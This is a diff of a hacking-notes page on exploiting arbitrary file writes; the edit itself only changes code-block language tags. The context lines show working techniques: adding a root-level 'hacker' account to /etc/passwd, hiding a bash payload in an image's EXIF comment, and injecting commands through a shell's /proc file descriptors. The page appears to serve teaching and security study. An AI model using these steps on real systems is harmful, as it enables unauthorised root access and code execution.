@@ -268,7 +268,7 @@ ssh $USER@$IP
 {% hint style="warning" %}
 Default installations of SSH don't allow logging in as `root`. To check this look at the `PermitRootLogin` option in `/etc/ssh/sshd_config`:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ grep PermitRootLogin /etc/ssh/sshd_config
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ grep PermitRootLogin /etc/ssh/sshd_config
 </strong>PermitRootLogin yes
 </code></pre>
 {% endhint %}
@@ -348,18 +348,18 @@ One common example is through [#deserialization](arbitrary-file-write.md#deseria
 
 The root user may edit `/etc/passwd` to add another root-level user with your own password. Then you can log in as that user and get root privileges:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ openssl passwd 'hacker'  # Generate password
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ openssl passwd 'hacker'  # Generate password
 </strong>aQeFa8LxllpT.
 </code></pre>
 
 Then if you somehow append the following line to the `/etc/passwd` file, you will be able to log in as root using the password "hacker":
 
-<pre class="language-shell"><code class="lang-shell">root:x:0:0:root:/root:/bin/bash
+<pre class="language-shell"><code class="lang-shellscript">root:x:0:0:root:/root:/bin/bash
 ...
 <strong>hacker:aQeFa8LxllpT.:0:0:root:/root:/bin/bash
 </strong></code></pre>
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ ssh hacker@$IP
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ ssh hacker@$IP
 </strong>Password: hacker
 # id
 uid=0(root) gid=0(root) groups=0(root)
@@ -442,7 +442,7 @@ See [this article](https://www.baeldung.com/linux/bashrc-vs-bash-profile-vs-prof
 
 As this only requires writing a bash script at the location, it may include any other garbage data before/after your payload if only it is separated by newlines. Bash will ignore syntax errors and keep executing commands until it exits or the end of the file is reached:
 
-<pre class="language-bash"><code class="lang-bash"><strong>exiftool -Comment=$'\nid > /tmp/pwned\n' example.png
+<pre class="language-bash"><code class="lang-shellscript"><strong>exiftool -Comment=$'\nid > /tmp/pwned\n' example.png
 </strong># test it locally:
 bash example.png
 </code></pre>
@@ -455,7 +455,7 @@ _Piped commands_ in Linux work by simply starting all given programs at the same
 sleep 999999 | sh
 ```
 
-<pre class="language-shell-session" data-title="In another terminal"><code class="lang-shell-session"><strong>$ ls -l /proc/$(pidof sleep)/fd
+<pre class="language-shellscript" data-title="In another terminal"><code class="lang-shellscript"><strong>$ ls -l /proc/$(pidof sleep)/fd
 </strong>lrwx------ 1 user user 0 -> /dev/pts/0
 <strong>l-wx------ 1 user user 1 -> 'pipe:[22221]'
 </strong>lrwx------ 1 user user 2 -> /dev/pts/0
@@ -471,13 +471,13 @@ With an arbitrary file write vulnerability, you can write to this pipe! This all
 echo id > /proc/$(pidof sh)/fd/0
 ```
 
-<pre class="language-shell-session" data-title="Receiving end"><code class="lang-shell-session">$ sleep 999999 | sh
+<pre class="language-shellscript" data-title="Receiving end"><code class="lang-shellscript">$ sleep 999999 | sh
 <strong>uid=1000(user) gid=1000(user) groups=1000(user)
 </strong></code></pre>
 
 Apart from pipes, this same idea applies to opened **sockets**. Some programs will open sockets for communication between each other, but you can write to this too. If the receiving end handles these insecurely you may be able to execute code similar to what's shown above.
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ ls -l /proc/$(pidof node)/fd
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ ls -l /proc/$(pidof node)/fd
 </strong>lrwx------ 1 root root 64 Mar 11 19:46 0 -> /dev/null
 l-wx------ 1 root root 64 Mar 11 19:46 1 -> 'pipe:[78136]'
 lr-x------ 1 root root 64 Mar 11 19:46 10 -> 'pipe:[75187]'
